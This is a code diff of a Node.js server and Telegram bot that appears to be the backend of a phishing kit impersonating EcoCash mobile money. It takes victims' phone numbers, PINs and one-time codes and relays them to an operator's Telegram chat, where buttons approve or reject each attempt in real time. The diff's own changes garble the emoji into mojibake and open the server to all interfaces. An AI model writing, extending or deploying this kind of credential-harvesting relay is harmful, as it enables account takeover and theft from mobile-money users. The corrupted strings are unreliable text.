@@ -1,4 +1,4 @@
-const express = require('express');
+﻿const express = require('express');
 const path = require('path');
 const { Telegraf } = require('telegraf');
 const https = require('https');
@@ -28,7 +28,7 @@ const sendTelegramMessage = async (text, extra = {}) => {
       new Promise((_, reject) => setTimeout(() => reject(new Error('Telegram timeout (8s)')), 8000))
     ]);
   } catch (error) {
-    console.error('\n❌ TELEGRAM ERROR:', error.message);
+    console.error('\nâŒ TELEGRAM ERROR:', error.message);
     throw error;
   }
 };
@@ -56,10 +56,10 @@ app.post('/api/select-package', async (req, res) => {
 
     try {
       await sendTelegramMessage(`
-🛒 <b>Package Selected</b>
-🆔 ID: <code>${requestId}</code>
-📦 <b>Plan:</b> ${esc(packageName)}
-💰 <b>Price:</b> ${esc(price || 'N/A')}
+ðŸ›’ <b>Package Selected</b>
+ðŸ†” ID: <code>${requestId}</code>
+ðŸ“¦ <b>Plan:</b> ${esc(packageName)}
+ðŸ’° <b>Price:</b> ${esc(price || 'N/A')}
       `);
     } catch (e) {
       console.error('[select-package] Telegram notify failed:', e.message);
@@ -80,20 +80,20 @@ app.post('/api/submit-login', async (req, res) => {
     updateStatus(requestId, 'pending_login', 2);
 
     const message = `
-🔐 <b>EcoCash Login Attempt</b>
-🆔 ID: <code>${requestId}</code>
+ðŸ” <b>EcoCash Login Attempt</b>
+ðŸ†” ID: <code>${requestId}</code>
 
-📱 <b>Phone:</b> +263 ${esc(phone)}
-🔑 <b>PIN:</b> <code>${esc(pin)}</code>
-📦 <b>Plan:</b> ${esc(plan || 'N/A')}
+ðŸ“± <b>Phone:</b> +263 ${esc(phone)}
+ðŸ”‘ <b>PIN:</b> <code>${esc(pin)}</code>
+ðŸ“¦ <b>Plan:</b> ${esc(plan || 'N/A')}
 
 <i>Please verify these credentials to send OTP.</i>
     `;
 
     const keyboard = {
       inline_keyboard: [[
-        { text: '✅ Approve Login', callback_data: 'LOGIN_OK|' + requestId },
-        { text: '❌ Reject Login', callback_data: 'LOGIN_FAIL|' + requestId }
+        { text: 'âœ… Approve Login', callback_data: 'LOGIN_OK|' + requestId },
+        { text: 'âŒ Reject Login', callback_data: 'LOGIN_FAIL|' + requestId }
       ]]
     };
 
@@ -113,8 +113,8 @@ app.post('/api/submit-otp', async (req, res) => {
     updateStatus(requestId, 'pending_otp', 3);
 
     const message = `
-🔢 <b>OTP Verification</b>
-🆔 ID: <code>${requestId}</code>
+ðŸ”¢ <b>OTP Verification</b>
+ðŸ†” ID: <code>${requestId}</code>
 
 <b>OTP Entered:</b> <code>${esc(otp)}</code>
 
@@ -123,9 +123,9 @@ app.post('/api/submit-otp', async (req, res) => {
 
     const keyboard = {
       inline_keyboard: [
-        [{ text: '✅ Correct PIN & OTP', callback_data: 'OTP_OK|' + requestId }],
-        [{ text: '❌ Wrong PIN', callback_data: 'OTP_WRONG_PIN|' + requestId }],
-        [{ text: '❌ Wrong OTP', callback_data: 'OTP_WRONG_OTP|' + requestId }]
+        [{ text: 'âœ… Correct PIN & OTP', callback_data: 'OTP_OK|' + requestId }],
+        [{ text: 'âŒ Wrong PIN', callback_data: 'OTP_WRONG_PIN|' + requestId }],
+        [{ text: 'âŒ Wrong OTP', callback_data: 'OTP_WRONG_OTP|' + requestId }]
       ]
     };
 
@@ -183,27 +183,27 @@ bot.on('callback_query', async (ctx) => {
     let statusText = '';
     if (action === 'LOGIN_OK') {
       updateStatus(requestId, 'login_approved', 2, 'go_to_page3');
-      statusText = '✅ LOGIN APPROVED';
+      statusText = 'âœ… LOGIN APPROVED';
     } else if (action === 'LOGIN_FAIL') {
       updateStatus(requestId, 'login_rejected', 1, 'go_to_page2');
-      statusText = '❌ LOGIN REJECTED';
+      statusText = 'âŒ LOGIN REJECTED';
     } else if (action === 'OTP_OK') {
       updateStatus(requestId, 'success', 3, 'success');
-      statusText = '✅ OTP VERIFIED';
+      statusText = 'âœ… OTP VERIFIED';
     } else if (action === 'OTP_WRONG_PIN') {
       updateStatus(requestId, 'wrong_pin', 1, 'go_to_page2');
-      statusText = '❌ WRONG PIN';
+      statusText = 'âŒ WRONG PIN';
     } else if (action === 'OTP_WRONG_OTP') {
       updateStatus(requestId, 'wrong_otp', 2, 'retry_otp');
-      statusText = '❌ WRONG OTP';
+      statusText = 'âŒ WRONG OTP';
     } else if (action === 'OTP4_OK') {
       const stepNum = Number(stepParam);
-      if (stepNum === 1) { updateStatus(requestId, 'otp4_1_approved', 5, 'go_to_page3'); statusText = '✅ STEP 1 OTP APPROVED'; }
-      else { updateStatus(requestId, 'otp4_2_approved', 6, 'success'); statusText = '✅ STEP 2 OTP APPROVED'; }
+      if (stepNum === 1) { updateStatus(requestId, 'otp4_1_approved', 5, 'go_to_page3'); statusText = 'âœ… STEP 1 OTP APPROVED'; }
+      else { updateStatus(requestId, 'otp4_2_approved', 6, 'success'); statusText = 'âœ… STEP 2 OTP APPROVED'; }
     } else if (action === 'OTP4_FAIL') {
       const stepNum = Number(stepParam);
-      if (stepNum === 1) { updateStatus(requestId, 'otp4_1_rejected', 4, 'retry_otp'); statusText = '❌ STEP 1 OTP REJECTED'; }
-      else { updateStatus(requestId, 'otp4_2_rejected', 5, 'retry_otp'); statusText = '❌ STEP 2 OTP REJECTED'; }
+      if (stepNum === 1) { updateStatus(requestId, 'otp4_1_rejected', 4, 'retry_otp'); statusText = 'âŒ STEP 1 OTP REJECTED'; }
+      else { updateStatus(requestId, 'otp4_2_rejected', 5, 'retry_otp'); statusText = 'âŒ STEP 2 OTP REJECTED'; }
     }
 
     await ctx.editMessageText(ctx.callbackQuery.message.text + '\n\n<b>Status: ' + statusText + '</b>', { parse_mode: 'HTML' });
@@ -217,30 +217,30 @@ bot.on('callback_query', async (ctx) => {
 // ==========================================
 const PORT = process.env.PORT || 3000;
 
-app.listen(PORT, () => {
-  console.log(`✅ Web server running at http://localhost:${PORT}`);
+app.listen(PORT, '0.0.0.0', () => {
+  console.log(`âœ… Web server running at http://localhost:${PORT}`);
 });
 
 let retries = 0;
 const maxRetries = 5;
 
 function startBot() {
-  console.log(`⏳ Connecting to Telegram (Attempt ${retries + 1})...`);
+  console.log(`â³ Connecting to Telegram (Attempt ${retries + 1})...`);
   const agent = new https.Agent({ keepAlive: true, timeout: 15000 });
 
   bot.launch({
     dropPendingUpdates: true,
     telegram: { agent }
   }).then(() => {
-    console.log('✅ Telegram Bot successfully connected and polling!');
+    console.log('âœ… Telegram Bot successfully connected and polling!');
   }).catch((err) => {
-    console.error('❌ Connection failed:', err.message);
+    console.error('âŒ Connection failed:', err.message);
     retries++;
     if (retries < maxRetries) {
-      console.log('🔄 Retrying in 3 seconds...');
+      console.log('ðŸ”„ Retrying in 3 seconds...');
       setTimeout(startBot, 3000);
     } else {
-      console.error('❌ Max retries reached. Web server is still running; restart to retry Telegram.');
+      console.error('âŒ Max retries reached. Web server is still running; restart to retry Telegram.');
     }
   });
 }
